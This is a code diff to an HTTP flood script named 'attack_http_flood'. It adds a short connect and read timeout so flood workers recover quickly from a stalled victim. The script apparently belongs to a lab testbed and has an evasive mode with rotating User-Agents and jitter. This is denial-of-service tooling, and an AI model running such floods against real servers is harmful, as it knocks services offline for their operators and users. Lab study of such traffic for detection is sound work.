@@ -10,6 +10,12 @@ connection per request would instead churn flow entries).
   bytes total, variable), rotating User-Agent, and a 0-2 ms jitter
   sleep on ~30% of requests.
 
+--timeout (default 0.5 s) bounds BOTH connect and read on every
+socket (http.client timeout covers connect; the live socket also
+gets settimeout), so a stalled/dropped victim costs at most ~0.5 s
+per request before the per-worker reconnect path runs -- baseline
+and evasive modes share this handling (no 5 s stalls).
+
 bytes_sent is an approximation: it counts the request line plus the
 Host/User-Agent/Cookie header bytes constructed by this agent (not
 http.client's implicit headers or TCP/TLS overhead; this agent is
@@ -54,6 +60,8 @@ def build_parser():
     parser.add_argument("--source-ip", default="10.10.1.2")
     parser.add_argument("--seed", type=int, default=42)
     parser.add_argument("--output", default=None)
+    parser.add_argument("--timeout", type=float, default=0.5,
+                        help="connect and read timeout in seconds (default 0.5)")
     return parser
 
 
@@ -102,9 +110,21 @@ def approx_request_bytes(path, headers):
 
 
 def new_connection(args):
-    return http.client.HTTPConnection(
-        args.target, args.port, timeout=5.0, source_address=(args.source_ip, 0)
-    )
+    timeout = float(getattr(args, "timeout", 0.5))
+    if timeout <= 0:
+        timeout = 0.5
+    # http.client applies timeout to connect (socket settimeout before
+    # connect) and to subsequent reads on that socket.
+    conn = http.client.HTTPConnection(
+        args.target, args.port, timeout=timeout,
+        source_address=(args.source_ip, 0))
+    sock = getattr(conn, "sock", None)
+    if sock is not None:
+        try:
+            sock.settimeout(timeout)
+        except Exception:
+            pass
+    return conn
 
 
 def worker(idx, args, counters, deadline):
@@ -131,6 +151,14 @@ def worker(idx, args, counters, deadline):
 
         counters.note_request(approx_request_bytes(path, headers))
         try:
+            # Connection timeout was set pre-connect via HTTPConnection;
+            # re-assert it on the now-live socket for reads.
+            live_sock = getattr(conn, "sock", None)
+            if live_sock is not None:
+                try:
+                    live_sock.settimeout(float(getattr(args, "timeout", 0.5)))
+                except Exception:
+                    pass
             conn.request("GET", path, headers=headers)
             resp = conn.getresponse()
             resp.read()
@@ -156,6 +184,9 @@ def worker(idx, args, counters, deadline):
 
 def main(argv=None):
     args = build_parser().parse_args(argv)
+    if args.timeout is None or float(args.timeout) <= 0:
+        print("attack_http_flood: --timeout must be > 0", file=sys.stderr)
+        return 2
     signal.signal(signal.SIGTERM, _signal_handler)
     signal.signal(signal.SIGINT, _signal_handler)
 
